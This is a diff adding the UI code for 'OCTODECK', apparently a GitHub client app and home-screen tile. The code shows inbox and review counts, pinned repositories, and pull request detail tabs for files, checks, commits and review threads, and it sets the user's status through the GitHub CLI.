+        let emo = trim(draft2)
+        if msg == "" && emo != "" {
+          warn = str.needStatus
+        } else {
+          if msg == "" {
+            run("gh api graphql -f query='mutation{changeUserStatus(input:{}){status{message emoji}}}' >/dev/null 2>&1")
+          } else {
+            run("gh api graphql -f query='mutation($m:String!,$e:String!){changeUserStatus(input:{message:$m,emoji:$e}){status{message emoji}}}' -f m=${sh(msg)} -f e=${sh(emo)} >/dev/null 2>&1")
+          }
+          draft = ""
+          draft2 = ""
+          sheet = ""
+          outLabel = str.done
+          out = str.statusSaved
+          refresh()
+          haptic("light")
+        }
+      } else if verb == "logout" {
+        terminal("gh auth logout", "GitHub")
+        refresh()
+        haptic("light")
+      } else {
+        warn = str.unknownAction
+      }
+      act = ""
+    }
+  }
+
+  Box {
+    fill: true
+    background: uiBg
+    radius: 4 * corners
+    onTap: { haptic("light"); screen() }
+    animate background: tween(300ms, "out")
+    HudGrid { fill: true }
+    Column {
+      fill: true
+      gap: 3
+      padding: 7
+      HazardStripe {}
+      Row {
+        fill: width
+        gap: 6
+        align: center
+        Box {
+          width: 26; height: 26
+          radius: 2 * corners
+          background: alpha(uiAccent, 0.14)
+          border: 1
+          borderColor: alpha(uiAccent, 0.4)
+          align: center
+          Glyph { kind: "logo"; size: 16; tint: uiAccent }
+        }
+        Column {
+          weight: 1
+          gap: 0
+          Text { text: "OCTODECK"; font: mono; fontSize: 11; bold: true; color: uiFg; letterSpacing: 1.2; maxLines: 1 }
+          Text { text: "● " + tileStatus; font: mono; fontSize: 7.5; bold: true; color: tileStatusTint; letterSpacing: 0.4; maxLines: 1 }
+        }
+        if !tileCompact {
+          ThemeButton { w: 58; tall: 23 }
+        }
+        Box {
+          width: 26; height: 26
+          radius: 2 * corners
+          background: alpha(uiAccent, 0.08)
+          border: 1
+          borderColor: alpha(uiAccent, 0.3)
+          align: center
+          scale: pressKey == "tilerefresh" ? 0.84 : 1
+          animate scale: spring(0.42, 540)
+          onPress: pressKey = "tilerefresh"
+          onRelease: { if pressKey == "tilerefresh" { pressKey = "" } }
+          onTap: { pressKey = ""; spin = spin + 360; refresh(); haptic("light") }
+          Box {
+            rotation: spin
+            animate rotation: tween(650ms, "linear")
+            Glyph { kind: "refresh"; size: 13; tint: uiFg }
+          }
+        }
+      }
+      if !loggedIn {
+        Column {
+          fill: width
+          gap: 3
+          padding: [6, 5]
+          background: uiCard
+          border: 1
+          borderColor: alpha(uiAccent, 0.28)
+          radius: 2 * corners
+          Text { text: str.tileConnectHint; font: mono; fontSize: 9; bold: true; color: uiFg; letterSpacing: 0.3; maxLines: 2 }
+          if tileSync {
+            Text { text: str.tileSyncHint; font: mono; fontSize: 8; color: uiMuted; letterSpacing: 0.2; maxLines: 2 }
+          }
+        }
+      } else {
+        Row {
+          fill: width
+          gap: 4
+          for s in (tileCompact ? [
+            { label: str.statInbox, value: "${unreadCount}", tint: uiAccent, go: "inbox" },
+            { label: str.statReviews, value: "${D.reviewsCount ?? 0}", tint: uiMaybe, go: "reviews" }
+          ] : [
+            { label: str.statInbox, value: "${unreadCount}", tint: uiAccent, go: "inbox" },
+            { label: str.statReviews, value: "${D.reviewsCount ?? 0}", tint: uiMaybe, go: "reviews" },
+            { label: str.statPrs, value: "${D.prsCount ?? 0}", tint: uiYes, go: "mine" },
+            { label: str.statWatch, value: "${len(watch)}", tint: uiMuted, go: "repos" }
+          ]) {
+            TileStat { label: s.label; value: s.value; tint: s.tint; go: s.go; compact: tileCompact }
+          }
+        }
+        if !tileCompact {
+          Text { text: "▌ " + upper(str.pinnedRepos) + (len(watch) > 0 ? "  ${len(repos)}/${len(watch)}" : ""); font: mono; fontSize: 8; bold: true; color: uiAccent; letterSpacing: 0.5; maxLines: 1 }
+          if len(repos) > 0 {
+            for i in range(min(tileRepoLimit, len(repos))) {
+              TileRepoRow { r: repos[i]; idx: i + 1 < 10 ? "0${i + 1}" : "${i + 1}" }
+            }
+          } else if watchEmptyBusy {
+            Text { text: str.watchLoading; font: mono; fontSize: 8; bold: true; color: uiAccent; letterSpacing: 0.3; maxLines: 1 }
+          } else if len(watch) == 0 {
+            Text { text: str.tilePinHint; font: mono; fontSize: 8; color: uiMuted; letterSpacing: 0.3; maxLines: 2 }
+          }
+        }
+      }
+    }
+  }
+
+  screen {
+    title: screenTitle
+    Box {
+      fill: true
+      background: uiBg
+      animate background: tween(300ms, "out")
+      HudGrid { fill: true }
+      Column {
+        fill: true
+        Row {
+          fill: width
+          gap: 6
+          align: center
+          padding: [9, 10, 7, 10]
+          if canBack {
+            BackButton {}
+          }
+          if !canBack {
+            Box {
+              width: 32; height: 32
+              radius: 3 * corners
+              background: alpha(uiAccent, 0.14 + 0.06 * (0.5 + 0.5 * sin(time * 2.4)))
+              border: 1
+              borderColor: alpha(uiAccent, 0.38)
+              align: center
+              Glyph { kind: "logo"; size: 18; tint: uiAccent }
+            }
+          }
+          Column {
+            weight: 1
+            gap: 0
+            Text { text: screenTitle; font: mono; fontSize: 13; bold: true; letterSpacing: 0.6; color: uiFg; maxLines: 1 }
+            Text { text: headerSub; font: mono; fontSize: 8; color: uiMuted; letterSpacing: 0.3; maxLines: 1 }
+          }
+          ThemeButton { w: 58; tall: 28 }
+          Box {
+            width: 30; height: 30
+            radius: 2 * corners
+            background: alpha(uiFg, 0.03)
+            border: 1
+            borderColor: uiLine
+            align: center
+            scale: pressKey == "toprefresh" ? 0.86 : 1
+            animate scale: spring(0.42, 540)
+            onPress: pressKey = "toprefresh"
+            onRelease: { if pressKey == "toprefresh" { pressKey = "" } }
+            onTap: { pressKey = ""; spin = spin + 360; refresh(); haptic("light") }
+            Box {
+              rotation: spin
+              animate rotation: tween(650ms, "linear")
+              Glyph { kind: "refresh"; size: 15; tint: uiFg }
+            }
+          }
+          if loggedIn && !subview {
+            Box {
+              width: 30; height: 30
+              radius: 2 * corners
+              background: tab == "settings" ? alpha(uiAccent, 0.14) : alpha(uiFg, 0.03)
+              border: 1
+              borderColor: tab == "settings" ? alpha(uiAccent, 0.5) : uiLine
+              align: center
+              scale: pressKey == "gear" ? 0.86 : 1
+              animate scale: spring(0.42, 540)
+              animate background: tween(200ms, "out")
+              onPress: pressKey = "gear"
+              onRelease: { if pressKey == "gear" { pressKey = "" } }
+              onTap: { pressKey = ""; tab = "settings"; selRepo = ""; sheet = ""; confirm = ""; q = ""; haptic("light") }
+              Box {
+                rotation: tab == "settings" ? 45 : 0
+                animate rotation: spring(0.45, 360)
+                Glyph { kind: "gear"; size: 15; tint: tab == "settings" ? uiAccent : uiFg }
+              }
+            }
+          }
+        }
+        HazardStripe { animated: true }
+        Column {
+          weight: 1
+          fill: width
+          gap: 8
+          padding: [8, 10, 6, 10]
+          if loggedIn && D.stale == true {
+            Notice { text: str.staleWarning + ((D.error ?? "") != "" ? " " + D.error : ""); tint: uiMaybe; glyphKind: "refresh" }
+          }
+          if confirm != "" {
+            ConfirmView {}
+          } else if sheet != "" {
+            SheetView {}
+          } else if detailOpen {
+            Column {
+              fill: true
+              scroll: true
+              gap: 8
+              onPull: refresh()
+              if !detailDataFresh {
+                Notice { text: str.detailLoading; tint: uiAccent; glyphKind: "spinner" }
+              } else if DD.ok != true {
+                Notice { text: detailErr != "" ? detailErr : str.error; tint: uiNo; glyphKind: "bell" }
+              } else {
+                Column {
+                  fill: width; gap: 8; padding: 12; background: uiCard; border: 1; borderColor: uiLine; radius: 4 * corners
+                  Row {
+                    gap: 6; align: center
+                    Pill { text: detailKind == "pr" ? str.kindPr : str.kindIssue; tint: detailKind == "pr" ? uiAccent : uiBlue }
+                    Pill { text: DI.merged == true ? str.stateMerged : detailClosed ? str.stateClosed : str.stateOpen; tint: DI.merged == true ? uiMagenta : detailClosed ? uiNo : uiYes }
+                    if DI.draft == true { Pill { text: str.draft; tint: uiMuted } }
+                    Box { weight: 1 }
+                    Text { text: "↗"; font: mono; fontSize: 13; color: uiAccent; padding: [2, 4]; onTap: { url(DI.url ?? ""); haptic("light") } }
+                  }
+                  Text { text: DI.title ?? ""; font: mono; fontSize: 14; bold: true; color: uiFg; maxLines: 4 }
+                  Row {
+                    gap: 6; align: center
+                    Text { text: "${detailRepo}#${detailNum}"; font: mono; fontSize: 8; color: uiMuted; maxLines: 1; weight: 1 }
+                    Text { text: "@${DI.author ?? ""}"; fontSize: 10; color: uiMuted; maxLines: 1 }
+                  }
+                  if detailKind == "pr" {
+                    Text { text: "${DI.head ?? ""} → ${DI.base ?? ""}  ·  ${str.prMeta(DI.additions ?? 0, DI.deletions ?? 0, DI.files ?? 0)}"; font: mono; fontSize: 9; color: uiMuted; maxLines: 2 }
+                  }
+                  Text { text: (DI.body ?? "") != "" ? DI.body : str.detailNoBody; fontSize: 11; color: (DI.body ?? "") != "" ? uiFg : uiMuted; maxLines: 8 }
+                  if len(DI.labels ?? []) > 0 {
+                    Row {
+                      gap: 4; align: center
+                      for l in take(DI.labels ?? [], 5) { Pill { text: l.name ?? ""; tint: uiAccent } }
+                    }
+                  }
+                  Row {
+                    fill: width; gap: 6; align: center
+                    Text { text: str.comment; font: mono; fontSize: 9; bold: true; letterSpacing: 0.4; padding: [9, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.14); color: uiAccent; onTap: { ctxRepo = detailRepo; ctxNum = detailNum; ctxKind = "comment"; ctxThread = ""; ctxLabel = DI.title ?? ""; sheet = "comment"; draft = ""; warn = ""; haptic("light") } }
+                    if DI.merged != true {
+                      ConfirmBtn { label: detailClosed ? str.reopenItem : str.closeItem; verb: detailClosed ? "reopen" : "close"; arg: "${detailKind}:${detailRepo}:${detailNum}"; ask: detailClosed ? str.confirmReopen(detailKind, detailRepo, detailNum) : str.confirmClose(detailKind, detailRepo, detailNum); kind: "solid"; tint: detailClosed ? uiYes : uiNo }
+                    }
+                  }
+                  if detailKind == "pr" && !detailClosed && DI.merged != true {
+                    Row {
+                      fill: width; gap: 6; align: center
+                      Text { text: str.approve; font: mono; fontSize: 9; bold: true; letterSpacing: 0.4; padding: [8, 5]; border: 1; borderColor: alpha(uiYes, 0.5); radius: 2 * corners; background: alpha(uiYes, 0.12); color: uiYes; onTap: { ctxRepo = detailRepo; ctxNum = detailNum; ctxKind = "review"; ctxMode = "approve"; ctxLabel = DI.title ?? ""; sheet = "review"; draft = ""; warn = ""; haptic("light") } }
+                      Text { text: str.requestChanges; font: mono; fontSize: 9; bold: true; letterSpacing: 0.4; padding: [8, 5]; border: 1; borderColor: alpha(uiMaybe, 0.5); radius: 2 * corners; background: alpha(uiMaybe, 0.12); color: uiMaybe; onTap: { ctxRepo = detailRepo; ctxNum = detailNum; ctxKind = "review"; ctxMode = "changes"; ctxLabel = DI.title ?? ""; sheet = "review"; draft = ""; warn = ""; haptic("light") } }
+                    }
+                  }
+                }
+                if detailKind == "pr" {
+                  Row {
+                    fill: width; gap: 4; align: center
+                    for dt in [
+                      { id: "overview", label: str.overview },
+                      { id: "files", label: "${str.dtabFiles} ${len(dFiles)}" },
+                      { id: "checks", label: "${str.dtabChecks} ${len(dChecks)}" },
+                      { id: "commits", label: "${str.dtabCommits} ${len(dCommits)}" },
+                      { id: "threads", label: "${str.dtabThreads} ${len(dThreads)}" }
+                    ] {
+                      Text {
+                        text: dt.label
+                        font: mono; fontSize: 8; bold: true; letterSpacing: 0.2; align: center; maxLines: 1; weight: 1
+                        padding: [7, 3]; radius: 2 * corners; border: 1
+                        borderColor: dtab == dt.id ? alpha(uiAccent, 0.55) : uiLine
+                        background: dtab == dt.id ? alpha(uiAccent, 0.16) : uiCard
+                        color: dtab == dt.id ? uiAccent : uiMuted
+                        scale: dtab == dt.id ? 1.04 : (pressKey == ("dt:" + dt.id) ? 0.92 : 1)
+                        animate scale: spring(0.42, 500)
+                        animate background: tween(180ms, "out")
+                        animate color: tween(160ms, "out")
+                        onPress: pressKey = "dt:" + dt.id
+                        onRelease: { if pressKey == ("dt:" + dt.id) { pressKey = "" } }
+                        onTap: { pressKey = ""; dtab = dt.id; dfile = ""; haptic("light") }
+                      }
+                    }
+                  }
+                }
+                if detailKind != "pr" || dtab == "overview" {
+                  SectionHead { titleText: upper(str.detailComments); detailText: "${len(DD.comments ?? [])}"; size: 9 }
+                  if len(DD.comments ?? []) == 0 {
+                    Text { text: str.detailNoComments; font: mono; fontSize: 9; color: uiMuted; padding: [8, 4] }
+                  } else {
+                    for c in DD.comments {
+                      Column {
+                        fill: width; gap: 4; padding: 10; background: uiCard; border: 1; borderColor: uiLine; radius: 3 * corners
+                        Row {
+                          gap: 6; align: center
+                          Text { text: "@${c.author ?? ""}"; font: mono; fontSize: 9; bold: true; color: uiAccent; maxLines: 1; weight: 1 }
+                          Ago { ts: c.ts ?? 0 }
+                        }
+                        Text { text: c.body ?? ""; fontSize: 11; color: uiFg; maxLines: 8 }
+                      }
+                    }
+                  }
+                } else if dtab == "files" {
+                  SectionHead { titleText: upper(str.dtabFiles); detailText: "${len(dFiles)}"; size: 9 }
+                  if len(dFiles) == 0 {
+                    Text { text: str.detailNoFiles; font: mono; fontSize: 9; color: uiMuted; padding: [8, 4] }
+                  } else {
+                    for f in take(dFiles, 30) {
+                      Column {
+                        fill: width; gap: 5; padding: 10; background: uiCard; border: 1; borderColor: uiLine; radius: 3 * corners
+                        Column {
+                          fill: width; gap: 5
+                          onTap: { dfile = dfile == (f.path ?? "") ? "" : (f.path ?? ""); haptic("light") }
+                          Row {
+                            gap: 6; align: center
+                            Text { text: (f.status ?? "") == "added" ? "A" : (f.status ?? "") == "removed" ? "D" : (f.status ?? "") == "renamed" ? "R" : "M"; font: mono; fontSize: 8; bold: true; align: center; color: uiAccent; padding: [2, 4]; border: 1; borderColor: alpha(uiAccent, 0.4); radius: 2 * corners; background: alpha(uiAccent, 0.10) }
+                            Text { text: f.path ?? ""; font: mono; fontSize: 9; bold: true; color: uiFg; weight: 1; maxLines: 2 }
+                            Text { text: "+${f.additions ?? 0} −${f.deletions ?? 0}"; font: mono; fontSize: 8; color: uiMuted; maxLines: 1 }
+                          }
+                        }
+                        if dfile == (f.path ?? "") {
+                          if (f.patch ?? "") == "" {
+                            Text { text: str.detailNoPatch; font: mono; fontSize: 8; color: uiMuted; padding: [4, 2] }
+                          } else {
+                            Column {
+                              fill: width; gap: 1; padding: [6, 6]; background: uiCard2; border: 1; borderColor: uiLine; radius: 2 * corners
+                              for ln in take(split(f.patch ?? "", "\n"), 20) {
+                                Text { text: ln; font: mono; fontSize: 7.5; maxLines: 1; color: startsWith(ln, "+") ? uiYes : startsWith(ln, "-") ? uiNo : startsWith(ln, "@") ? uiAccent : uiMuted }
+                              }
+                            }
+                          }
+                        }
+                      }
+                    }
+                  }
+                } else if dtab == "commits" {
+                  SectionHead { titleText: upper(str.dtabCommits); detailText: "${len(dCommits)}"; size: 9 }
+                  if len(dCommits) == 0 {
+                    Text { text: str.detailNoCommits; font: mono; fontSize: 9; color: uiMuted; padding: [8, 4] }
+                  } else {
+                    for cm in take(dCommits, 20) {
+                      Column {
+                        fill: width; gap: 4; padding: 10; background: uiCard; border: 1; borderColor: uiLine; radius: 3 * corners
+                        Column {
+                          fill: width; gap: 3
+                          onTap: { url(cm.url ?? ""); haptic("light") }
+                          Row {
+                            gap: 6; align: center
+                            Text { text: cm.sha ?? ""; font: mono; fontSize: 9; bold: true; color: uiAccent; maxLines: 1 }
+                            Text { text: "@${cm.author ?? ""}"; font: mono; fontSize: 8; color: uiMuted; maxLines: 1; weight: 1 }
+                            Ago { ts: cm.ts ?? 0 }
+                          }
+                          Text { text: cm.message ?? ""; font: mono; fontSize: 10; color: uiFg; maxLines: 3 }
+                        }
+                      }
+                    }
+                  }
+                } else if dtab == "checks" {
+                  SectionHead { titleText: upper(str.dtabChecks); detailText: "${len(dChecks)}"; size: 9 }
+                  if len(dChecks) == 0 {
+                    Text { text: str.detailNoChecks; font: mono; fontSize: 9; color: uiMuted; padding: [8, 4] }
+                  } else {
+                    for ck in take(dChecks, 30) {
+                      Row {
+                        fill: width; gap: 8; align: center; padding: 10; background: uiCard; border: 1; borderColor: uiLine; radius: 3 * corners
+                        Column {
+                          weight: 1; gap: 2
+                          Text { text: ck.name ?? ""; font: mono; fontSize: 10; bold: true; color: uiFg; maxLines: 2 }
+                          Row {
+                            gap: 6; align: center
+                            if (ck.app ?? "") != "" { Text { text: ck.app ?? ""; font: mono; fontSize: 7.5; color: uiMuted; maxLines: 1 } }
+                            if (ck.ts ?? 0) > 0 { Ago { ts: ck.ts ?? 0 } }
+                          }
+                        }
+                        Pill {
+                          text: upper(str.runLabel(ck.conclusion ?? "") != "" ? str.runLabel(ck.conclusion ?? "") : ((ck.status ?? "") == "in_progress" ? str.runRunning : (ck.status ?? "") == "queued" ? str.runQueued : (ck.conclusion ?? "") != "" ? (ck.conclusion ?? "") : "…"))
+                          tint: (ck.conclusion ?? "") == "success" ? uiYes : (ck.conclusion ?? "") == "failure" || (ck.conclusion ?? "") == "timed_out" ? uiNo : (ck.conclusion ?? "") == "skipped" ? uiMuted : uiMaybe
+                          pulse: (ck.conclusion ?? "") == "" && ((ck.status ?? "") == "in_progress" || (ck.status ?? "") == "queued")
+                        }
+                        if (ck.url ?? "") != "" {
+                          Text { text: "↗"; font: mono; fontSize: 12; color: uiAccent; padding: [2, 3]; onTap: { url(ck.url ?? ""); haptic("light") } }
+                        }
+                      }
+                    }
+                  }
+                } else {
+                  SectionHead { titleText: upper(str.dtabThreads); detailText: "${dUnresolved}/${len(dThreads)}"; size: 9 }
+                  if len(dThreads) == 0 {
+                    Text { text: str.detailNoThreads; font: mono; fontSize: 9; color: uiMuted; padding: [8, 4] }
+                  } else {
+                    for th in take(dThreads, 20) {
+                      Column {
+                        fill: width; gap: 6; padding: 10; background: uiCard; border: 1; borderColor: th.resolved == true ? uiLine : alpha(uiMaybe, 0.45); radius: 3 * corners
+                        Row {
+                          gap: 6; align: center
+                          Text { text: "${th.path ?? ""}${(th.line ?? 0) > 0 ? ":" : ""}${(th.line ?? 0) > 0 ? (th.line ?? 0) : ""}"; font: mono; fontSize: 9; bold: true; color: uiAccent; maxLines: 2; weight: 1 }
+                          if th.resolved == true { Pill { text: str.resolvedLabel; tint: uiYes } }
+                          else { Pill { text: str.unresolvedLabel; tint: uiMaybe } }
+                          if th.outdated == true { Pill { text: str.outdatedLabel; tint: uiMuted } }
+                        }
+                        for tc in take(th.comments ?? [], 5) {
+                          Column {
+                            fill: width; gap: 3; padding: 7; background: uiCard2; border: 1; borderColor: uiLine; radius: 2 * corners
+                            Row {
+                              gap: 6; align: center
+                              Text { text: "@${tc.author ?? ""}"; font: mono; fontSize: 8; bold: true; color: uiAccent; maxLines: 1; weight: 1 }
+                              Ago { ts: tc.ts ?? 0 }
+                              if (tc.url ?? "") != "" { Text { text: "↗"; font: mono; fontSize: 10; color: uiMuted; padding: [1, 3]; onTap: { url(tc.url ?? ""); haptic("light") } } }
+                            }
+                            Text { text: tc.body ?? ""; fontSize: 10; color: uiFg; maxLines: 6 }
+                          }
+                        }
+                        if (th.id ?? "") != "" {
+                          Row {
+                            fill: width; gap: 6; align: center
+                            Text { text: str.replyThread; font: mono; fontSize: 8; bold: true; letterSpacing: 0.3; padding: [7, 5]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiAccent, 0.12); color: uiAccent; onTap: { ctxRepo = detailRepo; ctxNum = detailNum; ctxKind = "thread"; ctxThread = th.id ?? ""; ctxLabel = "${th.path ?? ""}${(th.line ?? 0) > 0 ? ":" : ""}${(th.line ?? 0) > 0 ? (th.line ?? 0) : ""}"; sheet = "comment"; draft = ""; warn = ""; haptic("light") } }
+                            ActionBtn { label: th.resolved == true ? str.unresolveThread : str.resolveThread; verb: th.resolved == true ? "unresolve" : "resolve"; arg: th.id ?? ""; kind: "soft"; tint: th.resolved == true ? uiMaybe : uiYes }
+                          }
+                        }
+                      }
+                    }
+                  }
+                }
+              }
+            }
+          } else if !loggedIn {
+            ConnectView {}
+          } else if selRepo != "" {
+            RepoView {}
+          } else if tab == "deck" {
+            DeckView {}
+          } else if tab == "inbox" {
+            InboxView {}
+          } else if tab == "repos" {
+            ReposView {}
+          } else if tab == "you" {
+            YouView {}
+          } else {
+            SettingsView {}
+          }
+        }
+        if warn != "" {
+          Row {
+            fill: width
+            gap: 8
+            align: center
+            padding: [8, 10, 8, 10]
+            background: alpha(uiMaybe, 0.10)
+            border: 1
+            borderColor: alpha(uiMaybe, 0.34)
+            Glyph { kind: "bell"; size: 15; tint: uiMaybe }
+            Text { text: warn; fontSize: 11; color: uiFg; weight: 1; maxLines: 3 }
+            Box {
+              width: 26; height: 26
+              radius: 2 * corners
+              background: alpha(uiFg, 0.03)
+              border: 1
+              borderColor: alpha(uiMaybe, 0.34)
+              align: center
+              onTap: { warn = ""; out = ""; haptic("light") }
+              Glyph { kind: "x"; size: 13; tint: uiMuted }
+            }
+          }
+        } else if out != "" {
+          Row {
+            fill: width
+            gap: 8
+            align: center
+            padding: [8, 10, 8, 10]
+            background: alpha(uiYes, 0.10)
+            border: 1
+            borderColor: alpha(uiYes, 0.34)
+            Glyph { kind: "check"; size: 15; tint: uiYes }
+            Column {
+              weight: 1
+              gap: 1
+              if outLabel != "" { Text { text: outLabel; font: mono; fontSize: 8; color: uiMuted; letterSpacing: 0.3; maxLines: 1 } }
+              Text { text: out; fontSize: 11; color: uiFg; maxLines: 2 }
+            }
+            Box {
+              width: 26; height: 26
+              radius: 2 * corners
+              background: alpha(uiFg, 0.03)
+              border: 1
+              borderColor: alpha(uiYes, 0.34)
+              align: center
+              onTap: { out = ""; outLabel = ""; haptic("light") }
+              Glyph { kind: "x"; size: 13; tint: uiMuted }
+            }
+          }
+        }
+        if loggedIn && !subview {
+          Row {
+            fill: width
+            gap: 4
+            align: center
+            padding: [4, 8, 8, 8]
+            background: uiCard
+            border: 1
+            borderColor: uiLine
+            radius: 4 * corners
+            NavTab { label: str.navDeck; id: "deck"; kind: "navDeck"; weight: 1 }
+            NavTab { label: str.navInbox; id: "inbox"; kind: "navInbox"; badge: unreadCount; weight: 1 }
+            NavTab { label: str.navRepos; id: "repos"; kind: "navRepo"; weight: 1 }
+            NavTab { label: str.navYou; id: "you"; kind: "navYou"; weight: 1 }
+          }
+        }
+      }
+    }
+  }
+}
